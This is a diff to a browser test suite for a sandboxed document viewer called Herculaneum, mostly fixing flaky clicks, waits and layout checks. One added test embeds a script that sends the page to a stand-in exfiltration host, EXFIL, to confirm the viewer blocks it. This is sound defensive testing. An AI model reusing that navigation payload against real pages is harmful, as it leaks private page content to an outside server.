@@ -26,6 +26,10 @@ import { ORBIT, orbitIds, orbitItems, COMMENT_COLOURS, COMMENT_OPTIONS } from '.
 const ROOT = path.join(path.dirname(fileURLToPath(import.meta.url)), '..');
 const REVIEW = fs.readFileSync(path.join(ROOT, 'examples', 'review.html'), 'utf8');
 const WAIT = { timeout: 10000 };
+/** Two frames of the app's own page: a click lands in a document frame only once the page has drawn a frame that shows it, and a page that has nothing to animate draws none by itself. */
+/** A click into a sandboxed frame is lost until the frame itself has drawn twice, as well as its page. */
+const framePainted = (frame) => frame.locator('html').evaluate(() => new Promise((ok) => requestAnimationFrame(() => requestAnimationFrame(ok))));
+const painted = (page) => page.evaluate(() => new Promise((ok) => requestAnimationFrame(() => requestAnimationFrame(ok))));
 let scratch, browser, owner;
 const ENGINE = process.env.HERC_BROWSER || 'chrome';
 const LAUNCH = { chrome: () => launchChrome(), firefox: () => firefox.launch({ headless: true }), webkit: () => webkit.launch({ headless: true }) };
@@ -83,12 +87,15 @@ test('clicking a block opens a comment on it, and the posted comment shows on th
   const block = firstBlock(frame);
   await block.waitFor(WAIT);
   const blockId = await block.getAttribute('data-b');
+  await painted(page);
   await block.click();
   await page.getByRole('button', { name: 'comments' }).waitFor(WAIT);
   await page.getByText(`on ${blockId}`, { exact: false }).first().waitFor(WAIT);
   await page.getByLabel('New comment').fill('Is this still true after the last review?');
+  const saved = page.waitForResponse((r) => /\/comments$/.test(r.url()) && r.request().method() === 'POST', WAIT); // the comment shows at once and is saved a moment later
   await page.getByRole('button', { name: 'Comment', exact: true }).click();
   await page.getByText('Is this still true after the last review?').waitFor(WAIT);
+  await saved;
 
   await page.reload();
   await page.getByRole('button', { name: /^comments/ }).click();
@@ -155,7 +162,7 @@ test('a revision shows one checkmark per comment, previews the ticked ones, and 
 
   await card.getByRole('button', { name: 'Accept 1 of 2' }).click();
   await page.getByText('not applied').waitFor({ state: 'detached', ...WAIT });
-  assert.equal(await page.locator('#rev').innerText(), 'rev 2');
+  await page.waitForFunction(() => document.querySelector('#rev').innerText === 'rev 2', null, WAIT); // the old number rolls out for a moment
   const html = (await owner.get(`/api/docs/${doc}`)).body.html;
   assert.ok(html.includes('Add a comet') && !html.includes('--a: #ffd400'));
 
@@ -378,7 +385,7 @@ for (const [name, v] of Object.entries(LEAVING)) {
     const doc = await newDoc(`journey: leave by ${name}`, v.html);
     const { page, frame, context, outside } = await openWatched(doc);
     await page.waitForTimeout(800);
-    if (v.click) await frame.locator(v.click).click({ timeout: 3000 }).catch(() => {});
+    if (v.click) { await frame.locator(v.click).waitFor(WAIT).catch(() => {}); await page.getByRole('button', { name: /^proposals/ }).waitFor(WAIT); await painted(page); await framePainted(frame); await frame.locator(v.click).click({ timeout: 3000 }).catch(() => {}); }
     await page.waitForTimeout(1200);
     assert.deepEqual(outside, []);
     await context.close();
@@ -404,13 +411,21 @@ test('when a document tries to leave, the frame shows a Herculaneum notice, not 
   for (const [name, v] of Object.entries(NOTICE_CASES)) {
     const doc = await newDoc(`journey: notice ${name}`, v.html);
     const { page, frame, context } = await openWatched(doc);
-    if (v.click) await frame.locator(v.click).click(WAIT);
+    if (v.click) { await frame.locator(v.click).waitFor(WAIT); await page.getByRole('button', { name: /^proposals/ }).waitFor(WAIT); await painted(page); await framePainted(frame); await frame.locator(v.click).click(WAIT); }
     await frame.getByText('Herculaneum stopped this document from opening another page.').waitFor(WAIT);
     await page.getByText('Herculaneum stopped this document from opening another page.', { exact: true }).first().waitFor(WAIT);
     await page.getByRole('button', { name: 'Back to current' }).click();
     await frame.locator(v.back).waitFor(WAIT);
     await context.close();
   }
+});
+
+test('a document that tries to leave while it is still loading also gets the notice in its frame', needsScripts, async () => {
+  const doc = await newDoc('journey: notice at once', `<p id="t">secret figure 1234</p><script>location = '${EXFIL}/s?now';</script>`);
+  const { page, frame, context } = await openWatched(doc);
+  await frame.getByText('Herculaneum stopped this document from opening another page.').waitFor(WAIT);
+  await page.getByText('Herculaneum stopped this document from opening another page.', { exact: true }).first().waitFor(WAIT);
+  await context.close();
 });
 
 test('a read-only link page sends no request outside either, and shows the notice', needsClicks, async () => {
@@ -430,8 +445,9 @@ test('a read-only link page sends no request outside either, and shows the notic
 
 test('a document\'s own handler attributes and scripts still run in the sealed frame', needsScripts, async () => {
   const doc = await newDoc('journey: handlers', '<p id="s">before</p><button id="bad" onclick="}{ not javascript">bad</button><button id="end" onclick="</script>">end</button><button id="b" onclick="this.textContent = \'clicked\'">press</button><script>document.getElementById("s").textContent = "script ran";</script>');
-  const { frame, context, policy } = await openWatched(doc);
+  const { page, frame, context, policy } = await openWatched(doc);
   await frame.getByText('script ran').waitFor(WAIT);
+  await page.getByRole('button', { name: /^proposals/ }).waitFor(WAIT); await painted(page); await framePainted(frame); // a click into a frame that has not drawn yet is lost
   await frame.locator('#b').click();
   await frame.getByRole('button', { name: 'clicked' }).waitFor(WAIT); // a handler that cannot be parsed must not take the later ones with it
   assert.deepEqual(policy.filter((m) => !m.startsWith('pageerror')), []);
@@ -481,7 +497,9 @@ test('a document that adds handlers and scripts while it runs still works', need
 document.getElementById('host').innerHTML = '<button id="late" onclick="document.getElementById(\\'out\\').textContent = \\'late handler ran\\'">late</button>';
 var s = document.createElement('script'); s.textContent = "document.getElementById('host').dataset.added = 'yes'"; document.body.appendChild(s);
 </script>`);
-  const { frame, context, outside } = await openWatched(doc);
+  const { page, frame, context, outside } = await openWatched(doc);
+  await frame.locator('#late').waitFor(WAIT);
+  await painted(page);
   await frame.locator('#late').click(WAIT);
   await frame.getByText('late handler ran').waitFor(WAIT);
   assert.equal(await frame.locator('#host').getAttribute('data-added'), 'yes');
@@ -803,7 +821,7 @@ test('three pages chosen on the home page become private documents that open, an
 
   for (const u of UPLOADED) {
     await page.goto(scratch.base);
-    await page.getByRole('link', { name: u.title, exact: true }).first().click();
+    await page.getByRole('link', { name: new RegExp(`^${u.title.replace(/[.*+?^${}()|[\]\\]/g, '\\$&')}`) }).first().click();
     await page.waitForURL(/\/d\/\w+$/, WAIT);
     await page.frameLocator('#frame').getByText(u.seen).first().waitFor({ ...WAIT, state: 'attached' });
   }
@@ -833,9 +851,10 @@ test('the Report link on a document page and on a read-only link page sends the 
   const doc = await newDoc('journey: report a page');
   for (const shared of [false, true]) {
     const { page, context, policy } = await openWatched(doc, { shared });
-    page.once('dialog', (d) => d.accept('phishing page'));
+    page.on('dialog', (d) => { assert.fail(`the browser's own ${d.type()} box opened`); });
     const sent = page.waitForResponse((r) => r.url().endsWith('/report') && r.request().method() === 'POST', WAIT);
     await page.locator('#report').click();
+    await page.getByRole('dialog', { name: /What is wrong with this page/ }).getByRole('textbox').fill('phishing page'); await page.keyboard.press('Enter');
     assert.equal((await sent).status(), 201, shared ? 'share page' : 'document page');
     await page.locator('#rmsg').getByText('the operator was told').waitFor(WAIT);
     assert.deepEqual(policy, [], 'no policy violation');
@@ -844,14 +863,15 @@ test('the Report link on a document page and on a read-only link page sends the 
 });
 
 // F63, a bug: on a phone the viewer's frame was 150px tall, because the stylesheet's 60vh never applied, so a reader saw a few lines above the side panel.
-test('on a phone the viewer\'s document frame is 60% of the screen tall with the side panel below it, and a read-only link\'s frame is at least as tall', async () => {
+test('on a phone the viewer\'s document frame is at least 60% of the screen tall with the side panel a sheet below it, and a read-only link\'s frame is at least as tall', async () => {
   const PHONE = { width: 390, height: 844 };
   const tall = 0.6 * PHONE.height;
   const doc = await newDoc('journey: read on a phone');
   const { page, frame, context } = await openAs('owner@bench.test', doc, { viewport: PHONE });
   await firstBlock(frame).waitFor(WAIT);
+  await page.locator('#side.sheet').waitFor(WAIT);
   const viewer = await page.evaluate(() => { const f = document.querySelector('#frame').getBoundingClientRect(); return { height: f.height, bottom: f.bottom, side: document.querySelector('#side').getBoundingClientRect().top }; });
-  assert.ok(Math.abs(viewer.height - tall) < 1, `the viewer's frame is ${viewer.height}px tall, not ${tall}px`);
+  assert.ok(viewer.height >= tall, `the viewer's frame is ${viewer.height}px tall, less than ${tall}px`);
   assert.ok(viewer.side >= viewer.bottom - 1, `the side panel starts at ${viewer.side}px, above the frame's bottom at ${viewer.bottom}px`);
   await context.close();
   const reader = await browser.newContext({ viewport: PHONE });
@@ -1026,7 +1046,7 @@ test('with reduced motion the side panel shows at full opacity the moment a tab 
   const tabOpacity = (page) => page.evaluate(() => {
     const tab = [...document.querySelectorAll('.tabs button')].find((b) => /history/i.test(b.textContent));
     tab.click(); // React flushes a click's update before click() returns, so this reads the panel as it first appears
-    return getComputedStyle(document.querySelector('.tabs').nextElementSibling).opacity;
+    return getComputedStyle([...document.querySelectorAll('.panes .pane')].at(-1)).opacity;
   });
   const transition = (page) => page.evaluate(() => getComputedStyle(document.querySelector('header')).transitionDuration);
   const calm = await openAs('owner@bench.test', doc, { reducedMotion: 'reduce' });
@@ -1048,8 +1068,9 @@ test('in Minimal on a light document the selected tab and its count read at 4.5:
   await page.reload();
   await frame.locator('p').first().waitFor(WAIT);
   const v = await page.evaluate(() => {
-    const on = document.querySelector('.tabs button.on'), cnt = on.querySelector('.cnt');
-    return { tab: getComputedStyle(on).backgroundColor, label: getComputedStyle(on).color, count: getComputedStyle(cnt).color, theme: document.documentElement.dataset.theme };
+    // The marker is the selected tab's fill, and the copy of the labels clipped to it is what is read on it.
+    const on = document.querySelector('.tabs .lit .tabcopy:nth-child(' + (1 + [...document.querySelectorAll('.tabs button')].findIndex((b) => b.classList.contains('on'))) + ')'), cnt = on.querySelector('.cnt');
+    return { tab: getComputedStyle(document.querySelector('.tabs .mark')).backgroundColor, label: getComputedStyle(on).color, count: getComputedStyle(cnt).color, theme: document.documentElement.dataset.theme };
   });
   assert.equal(v.theme, 'minimal');
   assert.ok(ratio(v.label, v.tab) >= 4.5, `label ${v.label} on selected tab ${v.tab}`);
